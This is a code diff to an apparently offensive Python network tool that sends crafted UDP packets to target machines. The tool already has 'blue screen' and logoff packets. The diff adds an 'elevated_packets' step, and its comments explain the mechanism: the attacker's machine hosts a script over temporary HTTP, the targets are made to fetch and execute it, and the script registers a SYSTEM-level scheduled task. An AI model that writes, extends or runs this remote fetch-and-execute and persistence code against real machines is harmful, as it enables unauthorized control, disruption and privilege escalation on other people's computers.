@@ -3,6 +3,7 @@
 from app.packets.blue_screen import blue_screen_packets
 from app.packets.codec import pkg_sendlist, split_message
 from app.packets.constants import LOGOFF_COMMAND, basicCMD
+from app.packets.elevated import elevated_packets
 from app.system.net.targets import count_targets, get_ip
 from app.system.net.udp import send_tracked
 
@@ -47,7 +48,9 @@ def prepare_packets(options, report=None):
         if report:
             report("已准备 %d 条消息" % len(packets))
     if options.command:
-        packets.append(pkg_sendlist("-c", options.command))
+        # 命令正文塞进报文会超长，改由本机临时 HTTP 托管脚本，
+        # 报文只负责取回并执行，脚本自己注册 SYSTEM 计划任务。
+        packets.extend(elevated_packets(options.target, options.command))
     if options.extra in {"r", "s"}:
         packets.append(basicCMD["-" + options.extra].copy())
     elif options.extra == "l":
